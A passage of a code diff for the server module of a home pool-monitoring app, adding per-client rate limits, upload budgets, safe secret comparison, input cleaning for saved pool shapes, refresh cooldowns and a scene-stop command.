@@ -69,6 +69,10 @@ from . import aqualink
 from . import headers as HDR
 from . import switchlog
 
+# The page retries a write once, with a fresh token, when a refusal says this;
+# checks_review_integration holds the page's pattern to the wording here.
+BAD_TOKEN = "missing or bad token — reload the page"
+
 # Loopback by default, and the only way to change it is to say so explicitly.
 #
 # In a container "loopback" would mean "reachable by nothing", including the
@@ -190,17 +194,75 @@ IDENTITY_HEADERS = ("X-MS-CLIENT-PRINCIPAL-NAME",   # Azure App Service Easy Aut
 # here: that one saves the answer as this pool's volume, which is a write and
 # stays behind the gate.
 #
-# They still cost CPU and bandwidth — a 60 MB upload and an image decode — so
+# They still cost CPU and bandwidth — a photo upload and an image decode — so
 # they carry their own tighter rate limit rather than sharing the write budget.
 PUBLIC_POST = {"/api/pool-shape/compute", "/api/photo"}
 
-# How many uploaded photos may be DECODING at once. Two, because each one holds
+# How many uploaded photos may be DECODING at once. Few, because each one holds
 # its bytes plus a decoded bitmap, and the container has 512 MB for everything.
 # The public rate limit below bounds requests per minute and bounds nothing
 # about concurrency: it would happily admit thirty simultaneous decodes.
-_PHOTO_SLOTS = threading.Semaphore(2)
+#
+# TWO LIMITS, BECAUSE READING AND DECODING ARE DIFFERENT COSTS. The decode slot
+# is taken only once the body is complete: taken before the read, two slow
+# uploads held both slots for the whole read deadline and the tracer was down
+# for everybody. The READ has its own bound -- a few uploads at once, a total
+# byte budget, and a minimum rate -- so the allocations in flight are bounded
+# without a slow client holding the thing that decodes. The bytes stay
+# reserved until the request is answered, because the buffer lives through
+# the decode.
+#
+# ONE DECODE AT A TIME, AND ONE PHOTO'S BYTES IN FLIGHT, since the decode was
+# measured: a 24 Mpx HEIC -- a newer iPhone's default -- peaks near 310 MB in
+# its child. mem_limit has to hold this process, the bytes being read, the
+# copy the child stages in /tmp (a tmpfs, so it is memory too) and one
+# decode; t_the_photo_path_fits_in_the_containers_memory adds them up and
+# holds the sum under compose's mem_limit. It did not fit with two decodes, a 60 MB cap and
+# a 150 MB read budget, which is how one upload could take the server down.
+# And the decode runs in a child (pool_shape.prepare_photo_bounded), so a
+# decode that outgrows its budget anyway is the child the kernel kills, not
+# this process.
+PHOTO_SLOTS = 1
+_PHOTO_SLOTS = threading.Semaphore(PHOTO_SLOTS)
+PHOTO_MAX_BYTES = pool_shape.MAX_PHOTO_BYTES
+_UPLOADS = threading.Semaphore(3)
+UPLOAD_BUDGET = PHOTO_MAX_BYTES
+_upload_bytes = [0]
+_upload_lock = threading.Lock()
+# A body that has not arrived by now is not coming. Per-recv timeouts alone let a
+# client drip one byte every 29 seconds and hold an upload for ever.
+PHOTO_READ_DEADLINE_S = 120
+# ...and once the first few seconds are past, one arriving slower than this is
+# a drip, not a phone on a bad connection, and is dropped.
+UPLOAD_MIN_RATE, UPLOAD_GRACE_S = 64 * 1024, 5.0
+
+
+def reserve_upload(n):
+    """Take `n` bytes of the upload budget, or say there is no room."""
+    with _upload_lock:
+        if _upload_bytes[0] + n > UPLOAD_BUDGET:
+            return False
+        _upload_bytes[0] += n
+        return True
+
+
+def release_upload(n):
+    with _upload_lock:
+        _upload_bytes[0] = max(0, _upload_bytes[0] - n)
+
+# PER CLIENT, NOT PER PROCESS. One global bucket of 30 meant one noisy caller
+# took the calculator away from everybody else on the internet, and one stuck
+# tab took the write budget away from the household. Each bucket is keyed now:
+# the public one by client address (client_key()), the write one by identity.
+# The global ceiling stays, higher, because the per-client one is defeated by
+# anyone with more than one address and the CPU behind it is shared.
 PUBLIC_RATE, PUBLIC_WINDOW_S = 30, 60
+PUBLIC_RATE_ALL = 300
+# How many distinct clients the buckets remember. A flood of fresh addresses
+# must not be a memory leak; the oldest-touched bucket is forgotten first.
+_BUCKETS_MAX = 4096
 _public_hits = collections.deque()
+_public_by = collections.OrderedDict()
 
 # Both limiters read a deque, decide, and then append. In a threaded server that
 # gap lets roughly one extra request per concurrent thread through -- not
@@ -210,15 +272,51 @@ _public_hits = collections.deque()
 # mean what it says. One lock covers both; they are microseconds apart.
 _rate_lock = threading.Lock()
 
-def public_rate_ok():
+
+def _bucket_ok(buckets, key, limit, window, now):
+    """One keyed sliding window. Called under _rate_lock."""
+    q = buckets.get(key)
+    if q is None:
+        q = buckets[key] = collections.deque()
+        while len(buckets) > _BUCKETS_MAX:
+            buckets.popitem(last=False)
+    buckets.move_to_end(key)
+    while q and now - q[0] > window:
+        q.popleft()
+    if len(q) >= limit:
+        return False
+    q.append(now)
+    return True
+
+
+def public_rate_ok(client="-"):
     with _rate_lock:
         now = time.time()
         while _public_hits and now - _public_hits[0] > PUBLIC_WINDOW_S:
             _public_hits.popleft()
-        if len(_public_hits) >= PUBLIC_RATE:
+        if len(_public_hits) >= PUBLIC_RATE_ALL:
+            return False
+        if not _bucket_ok(_public_by, client, PUBLIC_RATE, PUBLIC_WINDOW_S, now):
             return False
         _public_hits.append(now)
         return True
+
+
+def same_secret(presented, want):
+    """Constant-time equality that cannot raise.
+
+    hmac.compare_digest refuses a str holding anything outside ASCII with a
+    TypeError, and every value compared here arrives in a header the CLIENT
+    chose. So a token, a Bearer or a proxy secret carrying one non-ASCII
+    character used to take the request down with a traceback instead of
+    refusing it. Bytes on both sides, and anything that still fails is "no".
+    """
+    try:
+        return hmac.compare_digest(
+            str(presented or "").encode("utf-8", "surrogatepass"),
+            str(want or "").encode("utf-8", "surrogatepass")) and bool(want)
+    except Exception:                                     # noqa: BLE001
+        return False
 
 
 # The last reason the token could not be looked up, for the operator. Not a
@@ -238,9 +336,9 @@ _on_previous_token = [0.0]
 def agent_token():
     """The shared secret the Pi presents, or None.
 
-    Every route to it — file, Key Vault, keychain — is inside
-    vault.agent_token() now, in that order, so the isolation guard covers all
-    three. This layer exists only to turn "could not ask" into something a
+    Every route to it — file, then Key Vault — is inside
+    vault.agent_token() now, in that order, so the isolation guard covers
+    both. This layer exists only to turn "could not ask" into something a
     person can read, rather than the silence it used to be: the `except
     Exception: return None` here was what let a Key Vault outage read as an
     unconfigured server, close every agent route and take the Pi off the air
@@ -275,17 +373,27 @@ HEARTBEAT_S = 20
 # docstring below can honestly call "seconds".
 
 RATE_LIMIT, RATE_WINDOW = 40, 60.0
-_writes = collections.deque()
+# Keyed by identity: one person's stuck tab spends that person's budget.
+_writes = collections.OrderedDict()
 
-def rate_ok():
+def rate_ok(who="-"):
     with _rate_lock:
-        now = time.monotonic()
-        while _writes and now - _writes[0] > RATE_WINDOW:
-            _writes.popleft()
-        if len(_writes) >= RATE_LIMIT:
-            return False
-        _writes.append(now)
-        return True
+        return _bucket_ok(_writes, who, RATE_LIMIT, RATE_WINDOW, time.monotonic())
+
+
+def exempt_from_write_limit(route, data):
+    """An OFF is never held back by the write budget.
+
+    The budget exists to slow a client spinning in a loop, and the cost of
+    slowing one is a few seconds. The cost of refusing "heater off" because
+    somebody else -- or the same person's other tab -- spent the minute's
+    budget is a gas heater left running. commands.is_off() is the one
+    statement of what counts as an off; the queue and the Pi still apply their
+    own command ceilings, which are the checks that protect the panel.
+    """
+    # A scene's Stop is nothing but offs (scenes.stop_steps), so it is one too.
+    return (route == "/api/control" and isinstance(data, dict)
+            and (CMD.is_off(data) or data.get("action") == "scene_stop"))
 
 def _s(v):
     """Whatever arrived, as text. JSON is not a form.
@@ -448,7 +556,9 @@ SETTABLE = {
     # base_url change and nothing leaves at all" — but an arbitrary STRING is
     # not the same freedom: it was accepting anything that survived .strip(),
     # including text with no scheme and nothing resembling a host.
-    "ai_base_url":      ("ai", "base_url", lambda v: _url(v)),
+    # And plain http only to this machine or the local network: see
+    # assistant.endpoint_problem, which ask() applies again on every call.
+    "ai_base_url":      ("ai", "base_url", lambda v: _ai_url(v)),
     "ai_model":         ("ai", "model", lambda v: _token(v, 128)),
     "pump_watts":       ("pool", "pump_watts",
                          lambda v: CLEAR if str(v).strip() == "" else
@@ -492,10 +602,14 @@ SETTABLE = {
     # Notifications. Every one of these is a switch or an address; the SMTP
     # password is deliberately absent, because it lives in its own file and this
     # endpoint has no business accepting one.
-    "n_desktop":     ("notify", "desktop",    _bool),
     "n_email":       ("notify", "email",      _bool),
     "n_collectors":  ("notify", "collectors", _bool),
     "n_chemistry":   ("notify", "chemistry",  _bool),
+    "n_daily":       ("notify", "daily",      _bool),
+    "n_anomalies":   ("notify", "anomalies",  _bool),
+    "n_schedules":   ("notify", "schedules",  _bool),
+    "n_filter":      ("notify", "filter",     _bool),
+    "n_stock":       ("notify", "stock",      _bool),
     "n_pool_heat":   ("notify", "pool_heat",  _bool),
     "n_spa_heat":    ("notify", "spa_heat",   _bool),
     "n_spa":         ("notify", "spa",        _bool),
@@ -512,7 +626,17 @@ SETTABLE = {
                            (v if re.fullmatch(r"[~/][\w./~-]{0,255}", v) else None)),
     "n_email_min_severity": ("notify", "email_min_severity",
                              lambda v: v if v in ("info", "serious", "critical") else None),
+    # How long anything may run -- a scene, a light, the spa -- before it is
+    # an alert. anomaly.RULES["left_on"]; blank goes back to its default, 0
+    # stops it. A column set in [anomaly.left_on] by hand still overrides it.
+    "n_running_hours": ("anomaly.left_on", "hours", lambda v: _running_hours(v)),
 }
+
+
+def _running_hours(v):
+    """0 (off), or 1 to 72 hours; CLEAR for blank; None meaning refuse."""
+    got = _bounded(v, 0, 72)
+    return got if got in (CLEAR, 0.0) or (got or 0) >= 1 else None
 
 def _host(v):
     """A hostname or IP, CLEAR for blank, None meaning refuse."""
@@ -574,6 +698,9 @@ WHY = {
     "n_smtp_credentials": "that must be a path beginning with ~ or / "
                           "(leave it empty to use the vault instead)",
     "n_email_min_severity": "the alert threshold must be info, serious or critical",
+    "ai_base_url": "the assistant's endpoint must be an https URL, or plain http "
+                   "only to this machine or the local network — the API key "
+                   "goes with every question",
 }
 
 
@@ -603,6 +730,15 @@ def _url(v):
     if not re.match(r"^https?://[A-Za-z0-9._~-]+(:\d{1,5})?(/[^\s\"\\]*)?$", u):
         return None
     return u
+
+
+def _ai_url(v):
+    """_url(), and also a place the API key may be sent."""
+    u = _url(v)
+    if not u:
+        return u
+    from . import assistant
+    return None if assistant.endpoint_problem(u) else u
 
 
 def _token(v, limit):
@@ -766,7 +902,9 @@ def _edit_toml(path, updates):
     fb, fa = _flat(before), _flat(after)
     for k in set(fb) | set(fa):
         if fb.get(k, _MISSING) != fa.get(k, _MISSING):
-            changed.add(k[-2:] if len(k) >= 2 else k)
+            # The section as a header spells it -- "anomaly.left_on" for a
+            # nested table -- because that is how `updates` names it.
+            changed.add((".".join(k[:-1]), k[-1]) if len(k) >= 2 else k)
     stray = sorted(changed - asked)
     if stray:
         raise ValueError(
@@ -1058,6 +1196,7 @@ def compute_pool_shape(data, cfg):
     for a figure every dose calculation multiplies through — you want to look at
     the breakdown, disagree with a depth, and try again before anything changes.
     """
+    data = clean_shape(data)
     err = _validate_shape(data)
     if err:
         return None, err
@@ -1068,6 +1207,92 @@ def compute_pool_shape(data, cfg):
     out["shape_summary"] = result.get("shape")
     out["saved"] = False
     return out, None
+
+
+# THE FIELDS A POOL SHAPE HAS, and what each one is. save_pool_shape stored
+# `dict(data)` -- whatever the browser posted, any key, any size, any type --
+# into pool_shape.json, which the private page reads back and renders. A record
+# that is shown later is kept to what the tracer and the stock-design form
+# actually send, typed, and nothing else.
+_SHAPE_NUM = ("shallow_ft", "deep_ft", "lobe_near_ft", "lobe_far_ft", "uniform_ft",
+              "flat_shallow", "flat_deep", "ledge_sqft", "ledge_depth_ft",
+              "ft_per_px", "length_ft", "width_ft", "spa_gallons", "preview_gallons")
+_SHAPE_CAMERA = ("img_w", "img_h", "focal35", "height_ft", "tilt_deg", "roll_deg")
+_SHAPE_SPA_NUM = ("depth_ft", "bench_width_ft", "bench_depth_ft", "step_sqft",
+                  "step_depth_ft")
+_SHAPE_MODELS = ("linear", "lobes", "constant")
+
+
+def _shape_num(v):
+    if isinstance(v, bool) or not isinstance(v, (int, float)):
+        return None
+    return v if math.isfinite(v) and abs(v) <= 1e7 else None
+
+
+def _shape_points(v, most):
+    """A list of at most `most` [x, y] number pairs, or None."""
+    if not isinstance(v, list) or len(v) > most:
+        return None
+    out = []
+    for p in v:
+        if not isinstance(p, (list, tuple)) or len(p) != 2:
+            return None
+        x, y = _shape_num(p[0]), _shape_num(p[1])
+        if x is None or y is None:
+            return None
+        out.append([x, y])
+    return out
+
+
+def clean_shape(data):
+    """Only the known keys of a pool shape, each of its own type.
+
+    Unknown keys are dropped and so is a known key of the wrong type -- the
+    browser sends null for an empty number field, which must not refuse the
+    save. A malformed outline is left out and then refused by _validate_shape
+    for lacking one, so the caller still gets the reason.
+    """
+    if not isinstance(data, dict):
+        return {}
+    out = {}
+    for k in _SHAPE_NUM:
+        n = _shape_num(data.get(k))
+        if n is not None:
+            out[k] = n
+    if isinstance(data.get("flip"), bool):
+        out["flip"] = data["flip"]
+    if data.get("model") in _SHAPE_MODELS:
+        out["model"] = data["model"]
+    t = data.get("template")
+    if t not in (None, "", False):
+        # Kept as given when it is text, so _validate_shape names the unknown
+        # design; anything else is refused there as not a design at all.
+        out["template"] = t[:64] if isinstance(t, str) else f"<{type(t).__name__}>"
+    pts = _shape_points(data.get("points"), 500)
+    if pts is not None:
+        out["points"] = pts
+    elif "points" in data:
+        out["points"] = "invalid"
+    r = data.get("rectify")
+    if isinstance(r, dict):
+        src, dst = _shape_points(r.get("src"), 4), _shape_points(r.get("dst"), 4)
+        if src and dst:
+            out["rectify"] = {"src": src, "dst": dst}
+    c = data.get("camera")
+    if isinstance(c, dict):
+        cam = {k: _shape_num(c.get(k)) for k in _SHAPE_CAMERA}
+        out["camera"] = {k: v for k, v in cam.items() if v is not None}
+    s = data.get("spa")
+    if isinstance(s, dict):
+        spa = {k: _shape_num(s.get(k)) for k in _SHAPE_SPA_NUM}
+        spa = {k: v for k, v in spa.items() if v is not None}
+        sp = _shape_points(s.get("points"), 500)
+        if sp is not None:
+            spa["points"] = sp
+        if isinstance(s.get("unit_feet"), bool):
+            spa["unit_feet"] = s["unit_feet"]
+        out["spa"] = spa
+    return out
 
 def _validate_shape(data):
     """Store a traced outline and adopt the volume it implies.
@@ -1105,6 +1330,10 @@ def _validate_shape(data):
     return None
 
 def save_pool_shape(data, cfg, who="local"):
+    # Cleaned BEFORE it is computed, so the stored inputs and the computed
+    # answer are the same record. preview_gallons is a question about this
+    # request, not part of the pool, and is not stored.
+    data = clean_shape(data)
     err = _validate_shape(data)
     if err:
         return None, err
@@ -1112,7 +1341,7 @@ def save_pool_shape(data, cfg, who="local"):
     if err:
         return None, err
 
-    record = dict(data)
+    record = {k: v for k, v in data.items() if k != "preview_gallons"}
     record["computed"] = result
     record["saved"] = dt.datetime.now().strftime("%Y-%m-%dT%H:%M:%S%z")
     pool_shape.save(record, cfg)
@@ -1180,20 +1409,11 @@ def send_test_notification(data, cfg, who="local"):
     # address list, and recorded nothing. "Who made this account send mail" is
     # exactly the question audit.py says it exists to answer months later.
     audit.record("notify.test", which, "requested", by=who, cfg=cfg)
-    if which == "desktop":
-        ok = watch._desktop("Test notification",
-                            "If you can see this, desktop alerts are working.",
-                            subtitle="poolhound")
-        # Two-tuples on BOTH branches. The success branch returned a bare dict,
-        # which the caller unpacked as `result, err = ...` -- yielding
-        # result="sent" and err="channel". So the one button whose entire
-        # purpose is to prove a channel works fired the notification and then
-        # told the operator it had failed, with an error message that was the
-        # second KEY of the dict it should have returned. The email branch below
-        # is a correct tuple, which is why this survived.
-        if ok:
-            return {"sent": True, "channel": "desktop"}, None
-        return None, "no desktop notifier available"
+    # EMAIL IS THE ONE CHANNEL. A desktop channel existed for running this on a
+    # workstation; poolhound runs on the server and the Pi, where it reached
+    # nobody, so it is gone and a request naming it is answered, not guessed.
+    if which != "email":
+        return None, f"no such channel: {which[:20]}"
     n = cfg.get("notify", {})
     if not n.get("email"):
         return None, "email is switched off — turn it on and save first"
@@ -1224,14 +1444,49 @@ def send_test_notification(data, cfg, who="local"):
 # handler below. A control whose only behaviour is to explain itself is not a
 # control. There is nothing to refresh: samples arrive on their own every
 # fifteen minutes, and the Collection tab says when the last one did.
+#
+# min_manual_h IS HOW SOON A MANUAL PULL MAY FOLLOW ANY ATTEMPT, scheduled or
+# not, read from runs.csv so a restart does not hand it back. The list of
+# sources was not even de-duplicated: ["waterguru"] * 5000 ran the collector
+# five thousand times on one press, against a vendor that asks for two calls a
+# day. Four hours still lets a person fetch the test the schedule missed (the
+# 2026-11-11 case cadence.py describes) and refuses a loop.
 REFRESHABLE = {
     "waterguru": {"script": "wg-collect", "label": "WaterGuru",
                   "cost": "spends one of the two API calls a day upstream asks for",
-                  "free": False},
+                  "free": False, "min_manual_h": 4},
     "leslies":   {"script": "leslies",    "label": "Leslie's",
                   "cost": "logs in as a browser; returns the whole history anyway",
-                  "free": False},
+                  "free": False, "min_manual_h": 1},
 }
+
+# One manual pull per source at a time, in this process.
+_refreshing = {k: threading.Lock() for k in REFRESHABLE}
+
+
+def refresh_too_soon(key, runs, now=None):
+    """Why `key` may not be pulled by hand right now, or None.
+
+    `runs` is runlog.rows(): newest first. Skipped and refused rows are not
+    attempts -- they spent nothing -- so only ok and failed count.
+    """
+    spec = REFRESHABLE[key]
+    now = now or dt.datetime.now().astimezone()
+    for r in runs or []:
+        if r.get("tool") != spec["script"] or r.get("outcome") not in ("ok", "failed"):
+            continue
+        try:
+            at = dt.datetime.strptime(r.get("at") or "", "%Y-%m-%dT%H:%M:%S%z")
+        except ValueError:
+            continue
+        age_h = (now - at).total_seconds() / 3600
+        if 0 <= age_h < spec["min_manual_h"]:
+            mins = int((spec["min_manual_h"] - age_h) * 60) + 1
+            return (f"{spec['label']} was pulled {int(age_h * 60)} minute(s) ago; "
+                    f"a manual pull waits {spec['min_manual_h']} hour(s) after "
+                    f"any pull ({spec['cost']}). Try again in about {mins} minute(s).")
+        return None
+    return None
 
 def save_credential(data, cfg):
     """Store one service login, encrypted.
@@ -1249,8 +1504,7 @@ def save_credential(data, cfg):
     pw = _s(data.get("password"))
     # Where it goes is the caller's choice, and both are real answers: the vault
     # for anything that can use it, a plain file for a deployment that cannot —
-    # a collector running as another user, a host with neither keychain nor
-    # managed identity. The page states the trade rather than hiding the option.
+    # a collector running as another user, a host with no managed identity. The page states the trade rather than hiding the option.
     store = _s(data.get("store") or "vault").strip()
     if store not in ("vault", "file"):
         return None, f"unknown store {store!r}"
@@ -1326,18 +1580,22 @@ def current_states():
     the same facts as of right now, in the shape the browser needs to paint them
     without re-rendering anything.
     """
-    from .render import rows as _rows, newest as _newest
-    try:
-        samples = _rows("samples.csv")
-    except Exception:
-        return {}
-    if not samples:
-        return {}
+    from .render import newest_in as _newest_in
     # newest(), not the last row appended. That was defect 10 of the acceptance
     # review and it was fixed on Home and nowhere else -- both labs return their
     # whole history on every pull and the agent re-pushes after a reconnect, so
     # a row arriving out of order is normal rather than exotic.
-    last = _newest(samples, "ts")
+    #
+    # newest_in() rather than newest(rows(...)): this runs on every poll of
+    # /api/health, and parsing the whole of samples.csv twice per poll to find
+    # one row was 0.65 s a poll at a year of samples. It is worked out once per
+    # version of the file.
+    try:
+        last = _newest_in("samples.csv", "ts")
+    except Exception:
+        return {}
+    if not last:
+        return {}
     COL = {d: c for d, c in CMD.STATE_COLUMN.items() if c}
     out = {}
     for dev, col in COL.items():
@@ -1356,9 +1614,7 @@ def current_states():
     # They are also the four numbers most recently added to make setpoints
     # readable, and the "now 88" beside the card was baked into the render --
     # the exact thing CLAUDE.md says must be fetched, never baked.
-    out["setpoints"] = {
-        dev: str(last.get(spec.get("value_column") or "", "")).strip()
-        for dev, spec in CMD.SETPOINTS.items()}
+    out["setpoints"] = {dev: CMD.setpoint_value(dev, last) for dev in CMD.SETPOINTS}
     return out
 
 
@@ -1382,12 +1638,11 @@ def pending_devices():
     """
     # Imported here rather than at module scope: render imports panels imports
     # server, and hoisting this turns a working program into a circular import.
-    from .render import rows as _rows, newest as _newest, when as _when
+    from .render import newest_in as _newest_in, when as _when
     try:
-        samples = _rows("samples.csv")
+        last = _newest_in("samples.csv", "ts")    # see current_states()
     except Exception:
         return {}
-    last = _newest(samples, "ts")
     last_at = _when(last.get("ts", ""))
     now = dt.datetime.now()
 
@@ -1546,27 +1801,21 @@ def ingest_sample(sample, cfg):
     if err or not (out or {}).get("stored"):
         return out, err
 
-    # OUTSIDE THE LOCK. The critical section is the dedup read plus the append;
-    # the render is neither, and it was held inside — 0.42s measured on a local
-    # SSD with eight rows, and the server renders 549 rows from six CSVs on a CIFS
-    # mount with actimeo=30 and writes 1.1 MB. locking.py sized its timeout for
-    # "sub-millisecond critical sections"; a slow share turned that into a real
-    # LockTimeout on the dose path, and a LockTimeout is a refused write.
+    # NOT IN THIS REQUEST. This rendered both builds before answering the
+    # agent -- outside the samples lock, which was the previous fix, but still
+    # on the push's own thread, twice per stored sample. renderer.py owns the
+    # render now: a stored sample marks the pages dirty and the serving
+    # process's thread renders them at most every SAMPLE_INTERVAL_S, since the
+    # live state on the page is fetched from /api/health and nobody is waiting
+    # on the picture. Where no thread is running (a test, a CLI) the render
+    # still happens here, and its failure is reported here, as it always was.
     #
-    # BOTH builds, and the caller no longer renders again: the handler rendered
-    # index.html and admin.html immediately after this returned, so every stored
-    # sample rendered admin.html twice.
-    #
-    # A failed re-render must not vanish. The row is stored either way — that is
-    # the important half and it has already happened — but the page the
-    # household reads then silently stays at the previous sample, which is the
-    # same "green result about the wrong thing" this all exists to prevent.
-    try:
-        from . import render
-        render.build(public=True)
-        render.build()
-    except Exception as e:
-        why = f"{type(e).__name__}: {e}"
+    # A failed re-render must not vanish. The row is stored either way -- that
+    # is the important half and it has already happened -- and the failure is
+    # kept by renderer.py for /api/health and written to runs.csv.
+    from . import renderer
+    covered, why = renderer.wait(renderer.request(urgent=False), timeout=0)
+    if why:
         out["rendered"] = False
         out["render_error"] = why
         print(f"ingest_sample: stored {ts} but the re-render FAILED: {why}",
@@ -1581,13 +1830,11 @@ migrate_columns = locking.migrate_columns
 
 
 def _ingest_sample_locked(sample, ts, path, cols):
-    # Under the lock, before anything reads or appends.
-    migrated = migrate_columns(path, cols)
-    if migrated:
-        added, n = migrated
-        print(f"samples.csv: added column(s) {added} to {n} existing rows",
-              file=sys.stderr, flush=True)
-
+    # THE CALLER HOLDS THE "samples" LOCK. The append below is
+    # locking.append_locked(), the migrate-then-append every writer of a shared
+    # CSV goes through; it used to be a bare open(path, "a") beside a
+    # migrate_columns() of its own, which also re-read the whole history on
+    # every push to check a header that append_locked() checks from one line.
     TAIL = 256 * 1024
     seen = set()
     if os.path.exists(path):
@@ -1613,12 +1860,11 @@ def _ingest_sample_locked(sample, ts, path, cols):
         print(f"ingest: the agent sent field(s) {extra} that samples.csv has no "
               f"column for; they were NOT stored. Add them to aqualink.COLS.",
               file=sys.stderr, flush=True)
-    new = not os.path.exists(path)
-    with open(path, "a", newline="") as f:
-        w = csv.DictWriter(f, fieldnames=cols, extrasaction="ignore")
-        if new:
-            w.writeheader()
-        w.writerow({c: sample.get(c, "") for c in cols})
+    migrated = locking.append_locked(path, cols, {c: sample.get(c, "") for c in cols})
+    if migrated:
+        added, n = migrated
+        print(f"samples.csv: added column(s) {added} to {n} existing rows",
+              file=sys.stderr, flush=True)
     # The render used to live here, INSIDE the lock. It is in ingest_sample now,
     # after the lock is released — see the reasoning there.
     return {"stored": True, "ts": ts}, None
@@ -1688,6 +1934,8 @@ def command(data, cfg, who):
     from . import schedule
     if data.get("action") == "scene":
         return run_scene(data, cfg, who)
+    if data.get("action") == "scene_stop":
+        return stop_scene(data, cfg, who)
     if data.get("_scene_off_after"):
         # A scene's own "then off after", validated when the scene was saved
         # (scenes.clean) and applied to its ON steps but the pump -- not the
@@ -1780,10 +2028,46 @@ def run_scene(data, cfg, who):
             "off_after_h": off_after}, None
 
 
+def stop_scene(data, cfg, who):
+    """Undo one scene: the ordinary off for each thing it switched on, heaters
+    first and the pump last, each through command() -- so each is audited,
+    checked by the Guard and retires the automatic off it made moot, exactly
+    as a press of that Off would. scenes.run_stop() decides the order and
+    when the pump is held. Answers in run_scene()'s shape."""
+    from . import scenes as SC
+    scene = SC.get(cfg, str(data.get("device") or "")[:16])
+    if scene is None:
+        return None, "no such scene — it may have been deleted"
+    ran = []
+
+    def press(off):
+        r, err = command(dict(off), cfg, who)
+        res = (r or {}).get("result")
+        why = err or (res.get("refused") or res.get("error") or "refused"
+                      if res is not None and not res.get("ok") else None)
+        if not why:
+            ran.append({"what": r.get("what"), "action": off["action"], "device": off["device"],
+                        "value": off["value"], "pending": bool(r.get("pending"))})
+        return not why, why
+    done, failed = SC.run_stop(scene, press)
+    if not done and not failed:
+        return None, "this scene switches nothing on, so there is nothing to stop"
+    left = "; ".join(f"{CMD.describe(o, cfg)}: {w}" for o, w in failed)
+    audit.record("scene.stop", scene["name"],
+                 (", ".join(CMD.describe(o, cfg) for o in done) or "nothing sent")
+                 + (f"; NOT {left}" if left else ""), by=who, cfg=cfg)
+    return {"what": f"stop scene {scene['name']}", "scene": scene["name"], "ran": ran,
+            "result": {"ok": not failed, **({"error": f"not stopped: {left}"} if failed else {})},
+            # Each one apart, for the page to say in lines rather than one run-on.
+            "not_stopped": [{"what": CMD.describe(o, cfg), "label": CMD.label_for(o["device"], cfg),
+                             "why": str(w).rstrip(". ")} for o, w in failed],
+            "pending": any(x["pending"] for x in ran)}, None
+
+
 def refresh_sources(data, cfg, who="local"):
     """Run collectors on demand.
 
-    Each is the same entry point launchd runs, invoked as a subprocess rather
+    Each is the same entry point cron runs, invoked as a subprocess rather
     than imported. That is deliberate: a collector that hangs or dies takes a
     child process with it instead of this server, and whatever it prints is
     exactly what would have appeared in its log — so a manual refresh debugs the
@@ -1794,9 +2078,18 @@ def refresh_sources(data, cfg, who="local"):
     want = data.get("sources") or []
     if not isinstance(want, list):
         return None, "sources must be a list"
-    want = [w for w in want if w in REFRESHABLE]
+    # De-duplicated, and only known names: a list is a set of choices here.
+    want = sorted({w for w in want if isinstance(w, str) and w in REFRESHABLE})
     if not want:
         return None, "nothing to refresh"
+    try:
+        from . import runlog
+        _runs = runlog.rows(cfg)
+    except Exception:                                     # noqa: BLE001
+        _runs = []
+    too_soon = [why for why in (refresh_too_soon(k, _runs) for k in want) if why]
+    if too_soon:
+        return None, " ".join(too_soon)
 
     # WaterGuru allows one or two calls a day and this is the button that spends
     # them; Leslie's logs in as a browser. A budget that can be exhausted by
@@ -1819,6 +2112,11 @@ def refresh_sources(data, cfg, who="local"):
         spec = REFRESHABLE[key]
         script = os.path.join(root, "bin", spec["script"])
         started = time.monotonic()
+        if not _refreshing[key].acquire(blocking=False):
+            results.append({"source": key, "label": spec["label"], "ok": False,
+                            "code": None, "seconds": 0,
+                            "message": "a pull of this source is already running"})
+            continue
         try:
             r = sp.run([py, script], capture_output=True, text=True, timeout=180,
                        cwd=root)
@@ -1840,6 +2138,8 @@ def refresh_sources(data, cfg, who="local"):
         except OSError as e:
             results.append({"source": key, "label": spec["label"], "ok": False,
                             "code": None, "seconds": 0, "message": str(e)})
+        finally:
+            _refreshing[key].release()
     return {"results": results}, None
 
 def edit_chemical(data, cfg, who="local"):
@@ -2144,7 +2444,8 @@ def save_correction(data, cfg, who):
 
 
 def save_maintenance(data, cfg, who):
-    """Mark a filter or a salt cell cleaned.
+    """Mark a filter or a salt cell cleaned, the plumbing changed, or the
+    WaterGuru pod's batteries replaced.
 
     equipment.py owns the record -- its columns, its tasks, the lock -- and
     this only reads the request. AUDITED like a dose, because it changes what
@@ -2192,22 +2493,91 @@ def combined_volume(pool_gal, spa_gal, shares):
     return (pool_gal or 0) + (spa_gal or 0) if shares else (pool_gal or 0)
 
 
-def save_settings(data, cfg):
-    # REFUSE A SAVE THAT WILL NOT SURVIVE. When POOLHOUND_DATA is set this is a
-    # deployment with a durable data directory, and a config.toml anywhere else
-    # is inside the container -- so every setting written to it (volume, targets,
-    # notification settings) is destroyed by the next --force-recreate while the
-    # page reports each save as succeeding. Better to refuse and say where the
-    # file belongs than to accept and lose it silently.
+def _not_durable(cfg):
+    """Why a config write here would not survive, or None.
+
+    REFUSE A SAVE THAT WILL NOT SURVIVE. When POOLHOUND_DATA is set this is a
+    deployment with a durable data directory, and a config.toml anywhere else
+    is inside the container -- so every setting written to it (volume, targets,
+    notification settings) is destroyed by the next --force-recreate while the
+    page reports each save as succeeding. Better to refuse and say where the
+    file belongs than to accept and lose it silently.
+    """
     durable = os.environ.get("POOLHOUND_DATA")
     if durable:
         want = os.path.join(os.path.expanduser(durable), "config.toml")
         have = os.path.abspath(cfg.get("_source") or "")
         if have != os.path.abspath(want):
-            return None, (f"this install keeps its data in {durable}, but the "
-                          f"config it loaded is at {have} — which is not durable "
-                          f"here, so a saved setting would be lost on the next "
-                          f"rebuild. Move it to {want} and restart.")
+            return (f"this install keeps its data in {durable}, but the "
+                    f"config it loaded is at {have} — which is not durable "
+                    f"here, so a saved setting would be lost on the next "
+                    f"rebuild. Move it to {want} and restart.")
+    return None
+
+
+def pause_status(cfg):
+    """What the Settings page shows about the pause. Fetched live: the page is
+    rendered in another process, and a pause ends on its own."""
+    from . import mailpause
+    st = mailpause.state(cfg)
+    return {"email": bool((cfg.get("notify") or {}).get("email")),
+            "paused": st["paused"], "forever": st["forever"],
+            "until": st["until"].isoformat() if st["until"] else None,
+            "line": mailpause.describe(st), "held": len(mailpause.held(cfg)),
+            "durations": list(mailpause.DURATIONS)}
+
+
+def pause_email(data, cfg, who="local"):
+    """Pause email for a while, until resumed, or resume it now.
+
+    Starting a pause sends one email saying so, past the pause itself: with two
+    addresses on the list, the other person is otherwise left wondering why the
+    pool went quiet. Resuming sends the held summary at once rather than at
+    the watchdog's next run.
+    """
+    from . import mailpause, watch
+    err = _not_durable(cfg)
+    if err:
+        return None, err
